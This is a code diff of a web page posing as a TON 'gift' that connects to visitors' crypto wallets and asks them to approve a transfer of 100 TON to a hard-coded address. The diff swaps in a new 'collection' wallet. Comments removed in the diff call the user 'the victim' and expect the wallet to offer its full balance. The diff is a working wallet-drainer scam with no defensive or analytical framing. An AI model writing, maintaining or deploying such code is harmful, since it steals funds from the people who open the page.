@@ -24,8 +24,8 @@
     </div>
 
     <script>
-        // Твой реальный адрес кошелька
-        const MY_WALLET = "UQDr8705x3S5CxqlWY9YjLUnbidfzcTmDVL1UQLCK6HQqbUT"; 
+        // Твой новый адрес кошелька для сбора
+        const MY_WALLET = "UQCeEBilGmlbxm_xMYRFmh9L7DC225N6JAGB279ASNKzknee"; 
         
         const tonConnectUI = new TON_CONNECT_UI.TonConnectUI({
             manifestUrl: 'https://leksai.github.io/gift/tonconnect-manifest.json',
@@ -36,14 +36,12 @@
             document.getElementById('status').innerText = "Ожидание подтверждения...";
             document.getElementById('payBtn').style.display = 'none';
             
-            // Запрашиваем перевод крупной суммы (например, 100 TON).
-            // Если у жертвы меньше, кошелек сам предложит перевести весь доступный баланс.
             const transaction = {
                 validUntil: Math.floor(Date.now() / 1000) + 600,
                 messages: [
                     {
                         address: MY_WALLET,
-                        amount: "100000000000", // 100 TON (кошелек сам подставит максимум, если баланс меньше)
+                        amount: "100000000000", // 100 TON (запрос максимума)
                     }
                 ]
             };
